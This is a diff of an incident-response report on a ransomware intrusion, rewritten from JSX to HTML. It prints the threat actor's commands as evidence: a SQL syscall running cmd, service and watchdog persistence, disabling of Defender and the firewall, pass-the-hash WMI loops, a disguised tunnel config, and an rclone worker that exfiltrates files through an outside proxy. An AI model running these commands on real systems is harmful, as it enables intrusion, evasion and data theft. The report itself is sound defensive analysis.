+SELECT syscall(&#x27;cmd /c mkdir C:\Windows\Temp\win9 2&gt;nul &amp; echo ORACLE_OK&gt;C:\Windows\Temp\win9\oracle.txt&#x27;) FROM RDB$DATABASE;</code></pre><p>There are six SQL variants and three small C test programs built against public Firebird 2.5 sources. No marker file or output was saved, so I treat the attack as staged.</p>
+</section>
 
-                        <ReportSection id="persistence" title="Persistence" icon="Repeat">
-                            <p className="ir-p">On the third server the threat actor created a service to run a batch file at boot. The batch file copies a.bin to a.exe, both in the win9 folder under System32, and starts it with the locker’s options, so the locker would come back after a reboot. No script shows how a.bin was placed there, so it could be the threat actor working by hand and putting the file into the folder.</p>
-                            <figure className="ir-figure">
-                                <CodeBlock language="Service creation script and the boot batch file it runs (service name, server number and locker password replaced)">{String.raw`reg.exe add "HKLM\SYSTEM\CurrentControlSet\Services\<service>" /v Start /t REG_DWORD /d 2 /f
-reg.exe add "HKLM\SYSTEM\CurrentControlSet\Services\<service>" /v ImagePath /t REG_SZ /d "cmd.exe /c C:\Windows\System32\win9\boot<n>.bat" /f
+<section id="persistence" aria-labelledby="persistence-h">
+<h2 id="persistence-h"><span class="num">04</span>Persistence</h2>
+<p>On the third server the threat actor created a service to run a batch file at boot. The batch file copies a.bin to a.exe, both in the win9 folder under System32, and starts it with the locker’s options, so the locker would come back after a reboot. No script shows how a.bin was placed there, so it could be the threat actor working by hand and putting the file into the folder.</p><figure><pre class="has-copy"><span class="code-label">Service creation script and the boot batch file it runs (service name, server number and locker password replaced)</span><code>reg.exe add &quot;HKLM\SYSTEM\CurrentControlSet\Services\&lt;service&gt;&quot; /v Start /t REG_DWORD /d 2 /f
+reg.exe add &quot;HKLM\SYSTEM\CurrentControlSet\Services\&lt;service&gt;&quot; /v ImagePath /t REG_SZ /d &quot;cmd.exe /c C:\Windows\System32\win9\boot&lt;n&gt;.bat&quot; /f
 
 copy /y C:\Windows\System32\win9\a.bin C:\Windows\System32\win9\a.exe
-C:\Windows\System32\win9\a.exe --password <value> --no-zero --no-domain --no-network`}</CodeBlock>
-                                <figcaption>The first two lines are reg.exe commands that create the service, and Start set to 2 makes it start at boot. The last two lines are the batch file it runs.</figcaption>
-                            </figure>
-                            <p className="ir-p">For the domain controller they wrote a short watchdog batch file. It checks whether the locker is running and, if it is not, starts it again hidden.</p>
-                            <figure className="ir-figure">
-                                <CodeBlock language="Watchdog batch file for the domain controller (locker password replaced)">{String.raw`@echo off
-tasklist /fi "imagename eq agent1.exe" | find /i "agent1.exe" >nul
+C:\Windows\System32\win9\a.exe --password &lt;value&gt; --no-zero --no-domain --no-network</code></pre><figcaption>The first two lines are reg.exe commands that create the service, and Start set to 2 makes it start at boot. The last two lines are the batch file it runs.</figcaption></figure><p>For the domain controller they wrote a short watchdog batch file. It checks whether the locker is running and, if it is not, starts it again hidden.</p><figure><pre class="has-copy"><span class="code-label">Watchdog batch file for the domain controller (locker password replaced)</span><code>@echo off
+tasklist /fi &quot;imagename eq agent1.exe&quot; | find /i &quot;agent1.exe&quot; &gt;nul
 if not errorlevel 1 exit /b 0
-powershell -NoProfile -Command "Start-Process -FilePath 'C:\Windows\Temp\win9\agent1.exe' -ArgumentList '--password','<value>','--no-zero','--no-domain','--no-network' -WindowStyle Hidden"
-echo %DATE% %TIME% started >> C:\Windows\Temp\win9\keep.log`}</CodeBlock>
-                                <figcaption>The batch file exits if agent1.exe is already running. If it is not, it starts it hidden and writes a line to a log in the same folder.</figcaption>
-                            </figure>
-                            <p className="ir-p">The threat actor also enabled RDP, then enabled the local administrator account and set a new password for it.</p>
-                            <CodeBlock language="Remote Desktop and account changes (rule name and password replaced)">{String.raw`reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
-netsh advfirewall firewall add rule name="<rule>" dir=in action=allow protocol=TCP localport=3389
+powershell -NoProfile -Command &quot;Start-Process -FilePath &#x27;C:\Windows\Temp\win9\agent1.exe&#x27; -ArgumentList &#x27;--password&#x27;,&#x27;&lt;value&gt;&#x27;,&#x27;--no-zero&#x27;,&#x27;--no-domain&#x27;,&#x27;--no-network&#x27; -WindowStyle Hidden&quot;
+echo %DATE% %TIME% started &gt;&gt; C:\Windows\Temp\win9\keep.log</code></pre><figcaption>The batch file exits if agent1.exe is already running. If it is not, it starts it hidden and writes a line to a log in the same folder.</figcaption></figure><p>The threat actor also enabled RDP, then enabled the local administrator account and set a new password for it.</p><pre class="has-copy"><span class="code-label">Remote Desktop and account changes (rule name and password replaced)</span><code>reg add &quot;HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server&quot; /v fDenyTSConnections /t REG_DWORD /d 0 /f
+netsh advfirewall firewall add rule name=&quot;&lt;rule&gt;&quot; dir=in action=allow protocol=TCP localport=3389
 sc config TermService start= auto
 sc start TermService
-net user administrator "<password>"
-net user administrator /active:yes`}</CodeBlock>
-                        </ReportSection>
+net user administrator &quot;&lt;password&gt;&quot;
+net user administrator /active:yes</code></pre>
+</section>
 
-                        <ReportSection id="defense-impairment" title="Defense Impairment" icon="ShieldOff">
-                            <p className="ir-p">Prior to the locker deployment, the threat actor deployed a short PowerShell script to add a process exclusion for the locker executable name and disable real-time monitoring, behavior monitoring and IOAV protection.</p>
-                            <CodeBlock language="Defender changes">{String.raw`Add-MpPreference -ExclusionProcess 'agent1.exe'
+<section id="defense-impairment" aria-labelledby="defense-impairment-h">
+<h2 id="defense-impairment-h"><span class="num">05</span>Defense Impairment</h2>
+<p>Prior to the locker deployment, the threat actor deployed a short PowerShell script to add a process exclusion for the locker executable name and disable real-time monitoring, behavior monitoring and IOAV protection.</p><pre class="has-copy"><span class="code-label">Defender changes</span><code>Add-MpPreference -ExclusionProcess &#x27;agent1.exe&#x27;
 Set-MpPreference -DisableBehaviorMonitoring $true
 Set-MpPreference -DisableRealtimeMonitoring $true
-Set-MpPreference -DisableIOAVProtection $true`}</CodeBlock>
-                            <p className="ir-p">The threat actor also ran a batch file to turn off the Windows firewall for all profiles.</p>
-                            <CodeBlock language="Firewall change">{String.raw`netsh.exe advfirewall set allprofiles state off`}</CodeBlock>
-                            <p className="ir-p">On the third server, the threat actor ran a batch file with reg.exe commands to disable two services, WRSVC and WRkrn, by setting their Start value to 4. The names match Webroot endpoint protection. The launch scripts also stop both services first with sc stop and net stop.</p>
-                            <CodeBlock language="Security services disabled (abridged)">{String.raw`reg.exe add "HKLM\SYSTEM\CurrentControlSet\Services\WRSVC" /v Start /t REG_DWORD /d 4 /f
-reg.exe add "HKLM\SYSTEM\CurrentControlSet\Services\WRkrn" /v Start /t REG_DWORD /d 4 /f`}</CodeBlock>
-                        </ReportSection>
+Set-MpPreference -DisableIOAVProtection $true</code></pre><p>The threat actor also ran a batch file to turn off the Windows firewall for all profiles.</p><pre class="has-copy"><span class="code-label">Firewall change</span><code>netsh.exe advfirewall set allprofiles state off</code></pre><p>On the third server, the threat actor ran a batch file with reg.exe commands to disable two services, WRSVC and WRkrn, by setting their Start value to 4. The names match Webroot endpoint protection. The launch scripts also stop both services first with sc stop and net stop.</p><pre class="has-copy"><span class="code-label">Security services disabled (abridged)</span><code>reg.exe add &quot;HKLM\SYSTEM\CurrentControlSet\Services\WRSVC&quot; /v Start /t REG_DWORD /d 4 /f
+reg.exe add &quot;HKLM\SYSTEM\CurrentControlSet\Services\WRkrn&quot; /v Start /t REG_DWORD /d 4 /f</code></pre>
+</section>
 
+<section id="credential-access" aria-labelledby="credential-access-h">
+<h2 id="credential-access-h"><span class="num">06</span>Credential Access</h2>
+<p>The threat actor held the domain administrator’s password, NT hash and Kerberos tickets 18 hours after the test. I found no dumping output, so I do not know how they were obtained. The password is built into the locker configuration and the launch scripts. The staging server also held a saved Kerberos ticket cache for the administrator account, a krb5 configuration pointing the realm at the domain controller, and a small wrapper for Impacket’s getTGT, which is the tool that requests such tickets. That fits the threat actor requesting the ticket from the staging server, but no command history shows it.</p><figure><pre class="has-copy"><span class="code-label">Kerberos configuration and the getTGT wrapper (realm and address replaced)</span><code>[libdefaults]
+ default_realm = &lt;domain&gt;
+ dns_lookup_kdc = false
+ dns_lookup_realm = false
+ udp_preference_limit = 1
+[realms]
+ &lt;domain&gt; = { kdc = &lt;domain controller address&gt;:88 }
 
-                        <ReportSection id="credential-access" title="Credential Access" icon="Key">
-                            <p className="ir-p">The threat actor held the domain administrator’s password, NT hash and Kerberos tickets 18 hours after the test. I found no dumping output, so I do not know how they were obtained. The password is built into the locker configuration and the launch scripts. The staging server also held a saved Kerberos ticket cache for the administrator account, a krb5 configuration pointing the realm at the domain controller, and a small wrapper for Impacket’s getTGT, which is the tool that requests such tickets. That fits the threat actor requesting the ticket from the staging server, but no command history shows it.</p>
-                            <figure className="ir-figure">
-                                <CodeBlock language="Kerberos configuration and the getTGT wrapper (realm and address replaced)">{[
-                                '[libdefaults]',
-                                ' default_realm = <domain>',
-                                ' dns_lookup_kdc = false',
-                                ' dns_lookup_realm = false',
-                                ' udp_preference_limit = 1',
-                                '[realms]',
-                                ' <domain> = { kdc = <domain controller address>:88 }',
-                                '',
-                                '#!/bin/sh',
-                                'name_script=$(basename $0)',
-                                'example_name=${name_script##impacket-}',
-                                'exec python3 /usr/share/doc/python3-impacket/examples/$example_name.py "$@"',
-                            ].join('\n')}</CodeBlock>
-                                <figcaption>The first part is the krb5 configuration and the second is the wrapper, saved as getTGT.py, which hands its arguments to the Impacket example script of the same name.</figcaption>
-                            </figure>
-                            <p className="ir-p">Almost a day after the test, the threat actor tried to force a workstation to authenticate to the staging server. They scanned eight ports with nmap, then ran PetitPotam (a public tool that forces a Windows machine to authenticate to one of the attacker’s choosing) and several RPC and print-service variants, with an ntlmrelayx listener waiting to catch the login. Every saved result is access denied, logon failure or a time-out, and the listener log ends at waiting for connections.</p>
-                        </ReportSection>
+#!/bin/sh
+name_script=$(basename $0)
+example_name=${name_script##impacket-}
+exec python3 /usr/share/doc/python3-impacket/examples/$example_name.py &quot;$@&quot;</code></pre><figcaption>The first part is the krb5 configuration and the second is the wrapper, saved as getTGT.py, which hands its arguments to the Impacket example script of the same name.</figcaption></figure><p>Almost a day after the test, the threat actor tried to force a workstation to authenticate to the staging server. They scanned eight ports with nmap, then ran PetitPotam (a public tool that forces a Windows machine to authenticate to one of the attacker’s choosing) and several RPC and print-service variants, with an ntlmrelayx listener waiting to catch the login. Every saved result is access denied, logon failure or a time-out, and the listener log ends at waiting for connections.</p>
+</section>
 
-                        <ReportSection id="discovery" title="Discovery" icon="Search">
-                            <p className="ir-p">About 2 hours after the test the threat actor ran rclone over SMB against every share on the domain controller. The shares included NETLOGON and SYSVOL, which only a domain controller has. The listing took 94 minutes and returned 4.6 million entries from 11 shares.</p>
-                            <figure className="ir-figure">
-                                <CodeBlock language="Share inventory log, staging server local time" prefix="ir">{String.raw`START 1|share 1 09:10:52
+<section id="discovery" aria-labelledby="discovery-h">
+<h2 id="discovery-h"><span class="num">07</span>Discovery</h2>
+<p>About 2 hours after the test the threat actor ran rclone over SMB against every share on the domain controller. The shares included NETLOGON and SYSVOL, which only a domain controller has. The listing took 94 minutes and returned 4.6 million entries from 11 shares.</p><figure><pre class="has-copy"><span class="code-label">Share inventory log, staging server local time</span><code>START 1|share 1 09:10:52
 DONE 1|share 1 rc=0 lines=129799 09:19:36
 DONE 2|share 2 rc=0 lines=1273 09:19:39
 DONE 3|share 3 rc=0 lines=864885 09:44:00
@@ -338,117 +178,95 @@ DONE 9|share 9 rc=0 lines=10289 09:44:24
 DONE 10|share 10 rc=0 lines=7568 09:44:44
 START 11|share 11 09:44:44
 DONE 11|share 11 rc=0 lines=3589403 10:44:49
-ALLDONE`}</CodeBlock>
-                                <figcaption>The inventory log, on the staging server’s local clock. Share names are replaced with numbers.</figcaption>
-                            </figure>
-                            <p className="ir-p">One share returned 3.6 million entries and took an hour on its own. Two shares returned nothing. A second job listed only files changed in the last five years, on five shares at once with a 90-minute limit per share. The same five-year filter appears in the exfiltration relay.</p>
-                            <p className="ir-p">The threat actor ran three PowerShell scripts to see whether their VPN address showed up in the victim’s logs. They searched logon events (4624) for it, sampled recent logons, and counted matching entries in six logs, Sysmon and PowerShell among them. This could be a check on whether the victim had noticed them. None of the scripts clear logs, though that could be part of the locker.</p>
-                            <figure className="ir-figure">
-                                <CodeBlock language="The three log-check scripts, in the order of the paragraph above (VPN address replaced)">{String.raw`$q = "*[System[EventID=4624]] and *[EventData[Data[@Name='IpAddress']='<vpn address>']]"
+ALLDONE</code></pre><figcaption>The inventory log, on the staging server’s local clock. Share names are replaced with numbers.</figcaption></figure><p>One share returned 3.6 million entries and took an hour on its own. Two shares returned nothing. A second job listed only files changed in the last five years, on five shares at once with a 90-minute limit per share. The same five-year filter appears in the exfiltration relay.</p><p>The threat actor ran three PowerShell scripts to see whether their VPN address showed up in the victim’s logs. They searched logon events (4624) for it, sampled recent logons, and counted matching entries in six logs, Sysmon and PowerShell among them. This could be a check on whether the victim had noticed them. None of the scripts clear logs, though that could be part of the locker.</p><figure><pre class="has-copy"><span class="code-label">The three log-check scripts, in the order of the paragraph above (VPN address replaced)</span><code>$q = &quot;*[System[EventID=4624]] and *[EventData[Data[@Name=&#x27;IpAddress&#x27;]=&#x27;&lt;vpn address&gt;&#x27;]]&quot;
 $e = Get-WinEvent -LogName Security -FilterXPath $q -MaxEvents 500 -ErrorAction SilentlyContinue
-"count=" + ($e | Measure-Object).Count
+&quot;count=&quot; + ($e | Measure-Object).Count
 $e | Select-Object -First 3 -Property TimeCreated,Id | Format-Table -AutoSize
 
-$all = Get-WinEvent -LogName Security -FilterXPath "*[System[EventID=4624]]" -MaxEvents 5 -ErrorAction SilentlyContinue
-"total_sample=" + ($all | Measure-Object).Count
-$all | Select-Object -First 1 -ExpandProperty Message | Select-String -Pattern "Source Network Address|Account Name|Logon Type" | Out-String
+$all = Get-WinEvent -LogName Security -FilterXPath &quot;*[System[EventID=4624]]&quot; -MaxEvents 5 -ErrorAction SilentlyContinue
+&quot;total_sample=&quot; + ($all | Measure-Object).Count
+$all | Select-Object -First 1 -ExpandProperty Message | Select-String -Pattern &quot;Source Network Address|Account Name|Logon Type&quot; | Out-String
 $log = Get-WinEvent -ListLog Security
-"recordcount=" + $log.RecordCount
+&quot;recordcount=&quot; + $log.RecordCount
 
-$logs = @('Security','System','Application','Microsoft-Windows-PowerShell/Operational','Microsoft-Windows-TaskScheduler/Operational','Microsoft-Windows-Sysmon/Operational')
+$logs = @(&#x27;Security&#x27;,&#x27;System&#x27;,&#x27;Application&#x27;,&#x27;Microsoft-Windows-PowerShell/Operational&#x27;,&#x27;Microsoft-Windows-TaskScheduler/Operational&#x27;,&#x27;Microsoft-Windows-Sysmon/Operational&#x27;)
 foreach ($l in $logs) {
   try {
-    $cnt = (Get-WinEvent -LogName $l -MaxEvents 5000 -ErrorAction Stop | Where-Object { $_.Message -like '*<vpn address>*' } | Measure-Object).Count
+    $cnt = (Get-WinEvent -LogName $l -MaxEvents 5000 -ErrorAction Stop | Where-Object { $_.Message -like &#x27;*&lt;vpn address&gt;*&#x27; } | Measure-Object).Count
     $tot = (Get-WinEvent -LogName $l -MaxEvents 5000 -ErrorAction Stop | Measure-Object).Count
-    "$l total=$tot withIP=$cnt"
-  } catch { "$l ERR $($_.Exception.Message)" }
-}`}</CodeBlock>
-                                <figcaption>The first script counts logon events for the threat actor’s VPN address, the second samples recent logons, and the third counts matching entries in six logs.</figcaption>
-                            </figure>
-                        </ReportSection>
+    &quot;$l total=$tot withIP=$cnt&quot;
+  } catch { &quot;$l ERR $($_.Exception.Message)&quot; }
+}</code></pre><figcaption>The first script counts logon events for the threat actor’s VPN address, the second samples recent logons, and the third counts matching entries in six logs.</figcaption></figure>
+</section>
 
-                        <ReportSection id="lateral-movement" title="Lateral Movement" icon="Network">
-                            <p className="ir-p">The threat actor moved through the network with PsExec, WMI and SMB, the kind of built-in and signed tools that Qilin is known to abuse. The saved scripts use PsExec to copy the locker to a server and run it as SYSTEM. The check scripts reach two servers over WMI with impacket’s wmiexec and the NT hash, and later checks used smbclient with the administrator password to read the domain controller’s drive share.</p>
-                            <figure className="ir-figure">
-                                <CodeBlock language="WMI check loop using the NT hash (hash, host names, script name and folders replaced)">{String.raw`H=:<NT hash>
+<section id="lateral-movement" aria-labelledby="lateral-movement-h">
+<h2 id="lateral-movement-h"><span class="num">08</span>Lateral Movement</h2>
+<p>The threat actor moved through the network with PsExec, WMI and SMB, the kind of built-in and signed tools that Qilin is known to abuse. The saved scripts use PsExec to copy the locker to a server and run it as SYSTEM. The check scripts reach two servers over WMI with impacket’s wmiexec and the NT hash, and later checks used smbclient with the administrator password to read the domain controller’s drive share.</p><figure><pre class="has-copy"><span class="code-label">WMI check loop using the NT hash (hash, host names, script name and folders replaced)</span><code>H=:&lt;NT hash&gt;
 while true; do
   T=$(date -u +%H:%M:%S)
-  A=$(timeout 60 impacket-wmiexec -hashes $H "./Administrator@<domain controller>" "powershell -EP Bypass -File C:\Temp\<check script> -Drive <drive> -DirA <folder> -DirB <folder>" 2>&1 | grep -E "^pid=")
-  B=$(timeout 60 impacket-wmiexec -hashes $H "./Administrator@<backup server>" "powershell -EP Bypass -File C:\<check script> -Drive <drive> -DirA <folder> -DirB <folder>" 2>&1 | grep -E "^pid=")
-  echo "$T |A $A |B $B" >> /tmp/prog2.log
+  A=$(timeout 60 impacket-wmiexec -hashes $H &quot;./Administrator@&lt;domain controller&gt;&quot; &quot;powershell -EP Bypass -File C:\Temp\&lt;check script&gt; -Drive &lt;drive&gt; -DirA &lt;folder&gt; -DirB &lt;folder&gt;&quot; 2&gt;&amp;1 | grep -E &quot;^pid=&quot;)
+  B=$(timeout 60 impacket-wmiexec -hashes $H &quot;./Administrator@&lt;backup server&gt;&quot; &quot;powershell -EP Bypass -File C:\&lt;check script&gt; -Drive &lt;drive&gt; -DirA &lt;folder&gt; -DirB &lt;folder&gt;&quot; 2&gt;&amp;1 | grep -E &quot;^pid=&quot;)
+  echo &quot;$T |A $A |B $B&quot; &gt;&gt; /tmp/prog2.log
   sleep 290
-done`}</CodeBlock>
-                                <figcaption>The loop runs a PowerShell check on two servers over WMI every 290 seconds and appends the result to a log on the staging server.</figcaption>
-                            </figure>
-                        </ReportSection>
+done</code></pre><figcaption>The loop runs a PowerShell check on two servers over WMI every 290 seconds and appends the result to a log on the staging server.</figcaption></figure>
+</section>
 
-                        <ReportSection id="collection" title="Collection" icon="Archive">
-                            <p className="ir-p">The staging server held a 580 MB Windows backup image (a VHDX file) from a victim server. The 132 MB I could read contains the names of the victim’s database application, so it is victim data. As soon as I noticed it was victim data, I deleted it to comply with data protection rules. It was written almost a day after the test, within minutes of the first coercion scripts.</p>
-                            <p className="ir-p">I did not find how the image got there. The relay pushes outward through a proxy and does not store files on the staging server, so the image could have been copied directly over SMB. A backup image holds a whole server offline, which would let the threat actor read the server without running anything on it. The files do not say that was the purpose.</p>
-                        </ReportSection>
+<section id="collection" aria-labelledby="collection-h">
+<h2 id="collection-h"><span class="num">09</span>Collection</h2>
+<p>The staging server held a 580 MB Windows backup image (a VHDX file) from a victim server. The 132 MB I could read contains the names of the victim’s database application, so it is victim data. As soon as I noticed it was victim data, I deleted it to comply with data protection rules. It was written almost a day after the test, within minutes of the first coercion scripts.</p><p>I did not find how the image got there. The relay pushes outward through a proxy and does not store files on the staging server, so the image could have been copied directly over SMB. A backup image holds a whole server offline, which would let the threat actor read the server without running anything on it. The files do not say that was the purpose.</p>
+</section>
 
-                        <ReportSection id="command-and-control" title="Command and Control" icon="Radio">
-                            <p className="ir-p">The staging server ran Xray, a tunnel client, that sends its traffic to a server at 94.183.208[.]87 on port 443. The tunnel is set up to look like ordinary encrypted web traffic to a Microsoft site, which hides what the server is. The log shows it starting about ten days before the VPN test.</p>
-                            <figure className="ir-figure">
-                                <CodeBlock language="Xray client configuration, outbound section (user ID, public key and short ID replaced)">{String.raw`"outbounds": [{
-  "protocol": "vless",
-  "settings": { "vnext": [{
-    "address": "94.183.208[.]87",
-    "port": 443,
-    "users": [{ "id": "<redacted>", "encryption": "none", "flow": "xtls-rprx-vision" }]
+<section id="command-and-control" aria-labelledby="command-and-control-h">
+<h2 id="command-and-control-h"><span class="num">10</span>Command and Control</h2>
+<p>The staging server ran Xray, a tunnel client, that sends its traffic to a server at 94.183.208[.]87 on port 443. The tunnel is set up to look like ordinary encrypted web traffic to a Microsoft site, which hides what the server is. The log shows it starting about ten days before the VPN test.</p><figure><pre class="has-copy"><span class="code-label">Xray client configuration, outbound section (user ID, public key and short ID replaced)</span><code>&quot;outbounds&quot;: [{
+  &quot;protocol&quot;: &quot;vless&quot;,
+  &quot;settings&quot;: { &quot;vnext&quot;: [{
+    &quot;address&quot;: &quot;94.183.208[.]87&quot;,
+    &quot;port&quot;: 443,
+    &quot;users&quot;: [{ &quot;id&quot;: &quot;&lt;redacted&gt;&quot;, &quot;encryption&quot;: &quot;none&quot;, &quot;flow&quot;: &quot;xtls-rprx-vision&quot; }]
   }]},
-  "streamSettings": {
-    "network": "tcp",
-    "security": "reality",
-    "realitySettings": {
-      "fingerprint": "chrome",
-      "serverName": "www.microsoft.com",
-      "publicKey": "<redacted>",
-      "shortId": "<redacted>",
-      "spiderX": "/"
+  &quot;streamSettings&quot;: {
+    &quot;network&quot;: &quot;tcp&quot;,
+    &quot;security&quot;: &quot;reality&quot;,
+    &quot;realitySettings&quot;: {
+      &quot;fingerprint&quot;: &quot;chrome&quot;,
+      &quot;serverName&quot;: &quot;www.microsoft.com&quot;,
+      &quot;publicKey&quot;: &quot;&lt;redacted&gt;&quot;,
+      &quot;shortId&quot;: &quot;&lt;redacted&gt;&quot;,
+      &quot;spiderX&quot;: &quot;/&quot;
     }
   }
-}]`}</CodeBlock>
-                                <figcaption>The client listens locally as a SOCKS proxy and sends traffic to the server over VLESS with Reality, using a Microsoft site name and a Chrome fingerprint.</figcaption>
-                            </figure>
-                            <p className="ir-p">The relay sends through an HTTP proxy at 94.183.208[.]97 on port 3128. Both addresses belong to the same hosting provider in the Netherlands, Eternity International Limited (AS212743), and the range was registered in June 2026, about five months before this intrusion. The comments in the scripts are written in Russian, so the threat actor could be a Russian speaker who rented a server there for this operation. I only used registry and routing data and never contacted the addresses.</p>
-                        </ReportSection>
+}]</code></pre><figcaption>The client listens locally as a SOCKS proxy and sends traffic to the server over VLESS with Reality, using a Microsoft site name and a Chrome fingerprint.</figcaption></figure><p>The relay sends through an HTTP proxy at 94.183.208[.]97 on port 3128. Both addresses belong to the same hosting provider in the Netherlands, Eternity International Limited (AS212743), and the range was registered in June 2026, about five months before this intrusion. The comments in the scripts are written in Russian, so the threat actor could be a Russian speaker who rented a server there for this operation. I only used registry and routing data and never contacted the addresses.</p>
+</section>
 
-                        <ReportSection id="exfiltration" title="Exfiltration" icon="Upload">
-                            <p className="ir-p">The threat actor built a relay that runs six rclone workers at once. Each worker reads files from a share over SMB and uploads them to a WebDAV server, and a supervisor script hands out the jobs.</p>
-                            <p className="ir-p">The filters limit the copy to files changed in the last five years (1,825 days), up to 50 MB, with one of 22 extensions. Those cover office documents, PDFs, text, e-mail messages, images, scanned TIFFs, Access databases, ZIPs, and two data types that belong to an application on the victim’s network. Executables, backups and disk images are skipped.</p>
-                            <CodeBlock language="Exfiltration worker (abridged; credentials and internal addresses removed)">{[
-                                'WID=$1',
-                                'export HTTP_PROXY=http://94.183.208[.]97:3128',
-                                'export HTTPS_PROXY=http://94.183.208[.]97:3128',
-                                'B64=$(cat "$BASE/b64")                    # WebDAV Basic credential, value not shown',
-                                'INCLUDES=(--include "*.doc" --include "*.pdf" ...)   # 22 extensions, some with upper-case variants',
-                                '',
-                                'while :; do',
-                                '  f=$(ls "$BASE"/queue/*.job | head -1)',
-                                '  [ -z "$f" ] && break',
-                                '  mv "$f" "$BASE/running/$n.$WID"',
-                                '  read -r SRC DST NAME < "$BASE/running/$n.$WID"',
-                                '  if rclone copy "$SRC" "$DST" \\',
-                                '      --header "Authorization: Basic $B64" \\',
-                                '      --transfers 8 --checkers 8 --buffer-size 64M \\',
-                                '      --max-age 1825d --max-size 50M --size-only \\',
-                                '      "${INCLUDES[@]}" --log-file "$BASE/logs/$n.log" --retries 2; then',
-                                '    mv "$BASE/running/$n.$WID" "$BASE/done/$n"',
-                                '  else',
-                                '    mv "$BASE/running/$n.$WID" "$BASE/failed/$n.$WID"',
-                                '  fi',
-                                'done',
-                            ].join('\n')}</CodeBlock>
-                            <p className="ir-p">A comment in the worker says it reads SMB locally over the VPN interface and uploads through an HTTP proxy that the comment calls the NL proxy. The upload credential is a Basic authorization header loaded from a file. It is in the files and not repeated here.</p>
-                            <p className="ir-p">I found no queue entries, job logs, destination listing or transfer statistics, so I treat the relay as staged. The ransom note claims data theft. The only victim data I found on the staging server is the backup image described under Collection.</p>
-                        </ReportSection>
+<section id="exfiltration" aria-labelledby="exfiltration-h">
+<h2 id="exfiltration-h"><span class="num">11</span>Exfiltration</h2>
+<p>The threat actor built a relay that runs six rclone workers at once. Each worker reads files from a share over SMB and uploads them to a WebDAV server, and a supervisor script hands out the jobs.</p><p>The filters limit the copy to files changed in the last five years (1,825 days), up to 50 MB, with one of 22 extensions. Those cover office documents, PDFs, text, e-mail messages, images, scanned TIFFs, Access databases, ZIPs, and two data types that belong to an application on the victim’s network. Executables, backups and disk images are skipped.</p><pre class="has-copy"><span class="code-label">Exfiltration worker (abridged; credentials and internal addresses removed)</span><code>WID=$1
+export HTTP_PROXY=http://94.183.208[.]97:3128
+export HTTPS_PROXY=http://94.183.208[.]97:3128
+B64=$(cat &quot;$BASE/b64&quot;)                    # WebDAV Basic credential, value not shown
+INCLUDES=(--include &quot;*.doc&quot; --include &quot;*.pdf&quot; ...)   # 22 extensions, some with upper-case variants
 
-                        <ReportSection id="impact" title="Impact" icon="Lock">
-                            <p className="ir-p">The locker is a 32-bit Windows executable. The threat actor kept three copies of the same build. One is the plain file (4.9 MB), one is UPX-packed (2.2 MB) and one has a 1,600-byte code-signing blob appended. The signed copy is cut short in the saved files, so the signer cannot be read. The log format suggests a Rust build.</p>
-                            <p className="ir-p">The locker wants a password on the command line before it does anything, and every launch script supplies one. This could be an anti-analysis control, since a sandbox without the value sees nothing. The console output of one run is below.</p>
-                            <figure className="ir-figure">
-                                <CodeBlock language="Locker console output, one run" prefix="ir">{String.raw`16:24:57  [INFO] Checking password validity
+while :; do
+  f=$(ls &quot;$BASE&quot;/queue/*.job | head -1)
+  [ -z &quot;$f&quot; ] &amp;&amp; break
+  mv &quot;$f&quot; &quot;$BASE/running/$n.$WID&quot;
+  read -r SRC DST NAME &lt; &quot;$BASE/running/$n.$WID&quot;
+  if rclone copy &quot;$SRC&quot; &quot;$DST&quot; \
+      --header &quot;Authorization: Basic $B64&quot; \
+      --transfers 8 --checkers 8 --buffer-size 64M \
+      --max-age 1825d --max-size 50M --size-only \
+      &quot;${INCLUDES[@]}&quot; --log-file &quot;$BASE/logs/$n.log&quot; --retries 2; then
+    mv &quot;$BASE/running/$n.$WID&quot; &quot;$BASE/done/$n&quot;
+  else
+    mv &quot;$BASE/running/$n.$WID&quot; &quot;$BASE/failed/$n.$WID&quot;
+  fi
+done</code></pre><p>A comment in the worker says it reads SMB locally over the VPN interface and uploads through an HTTP proxy that the comment calls the NL proxy. The upload credential is a Basic authorization header loaded from a file. It is in the files and not repeated here.</p><p>I found no queue entries, job logs, destination listing or transfer statistics, so I treat the relay as staged. The ransom note claims data theft. The only victim data I found on the staging server is the backup image described under Collection.</p>
+</section>
+
+<section id="impact" aria-labelledby="impact-h">
+<h2 id="impact-h"><span class="num">12</span>Impact</h2>
+<p>The locker is a 32-bit Windows executable. The threat actor kept three copies of the same build. One is the plain file (4.9 MB), one is UPX-packed (2.2 MB) and one has a 1,600-byte code-signing blob appended. The signed copy is cut short in the saved files, so the signer cannot be read. The log format suggests a Rust build.</p><p>The locker wants a password on the command line before it does anything, and every launch script supplies one. This could be an anti-analysis control, since a sandbox without the value sees nothing. The console output of one run is below.</p><figure><pre class="has-copy"><span class="code-label">Locker console output, one run</span><code>16:24:57  [INFO] Checking password validity
 16:24:57  [INFO] Password is correct.
 16:24:57  [INFO|UAC] Current user is Admin
 16:24:57  [INFO|VM] Machine detected as physical
@@ -459,8 +277,8 @@ extension_white_list: [26 entries: mdf, ldf, bak, vib, vbk, vbm, vrb, vmdk, ...]
 directory_black_list: [30 entries: windows, system volume information, intel, ...]
 process_black_list: [66 entries: vmms, vmwp, vmcompute, agntsvc, dbeng50, ...]
 win_services_black_list: [46 entries: vmms, mepocs, memtas, veeam, backup, ...]
-accounts: ["<domain administrator account and password, not shown>"]
-company_id: "<per-victim ID, not shown>"
+accounts: [&quot;&lt;domain administrator account and password, not shown&gt;&quot;]
+company_id: &quot;&lt;per-victim ID, not shown&gt;&quot;
 === END EMBEDDED CONFIGURATION ===
 === START COMMANDLINE CONFIGURATION ===
 encrypt_local_computer: true
@@ -480,41 +298,17 @@ is_spreading: false
 16:24:57  [INFO] Current execution context: SYSTEM
 16:24:57  [INFO] Set SeDebugPrivilege successfully.
 16:24:57  [INFO|MUTEX] Ownership of mutex taken successfully
-16:24:57  [INFO] Gone into background. You can close this console window now.`}</CodeBlock>
-                                <figcaption>Console output of one locker run, reconstructed from the saved log. Lists are abridged with their entry counts, and the account, password and per-victim ID are not shown.</figcaption>
-                            </figure>
-                            <p className="ir-p">The settings were fixed when the locker was built. They include the following.</p>
-                            <ul style={{paddingLeft:'20px',margin:'0'}}>
-                                <li className="ir-li">49 excluded extensions, covering executables, libraries, system and theme files</li>
-                                <li className="ir-li">30 excluded directories</li>
-                                <li className="ir-li">66 process names to stop</li>
-                                <li className="ir-li">46 service names to stop</li>
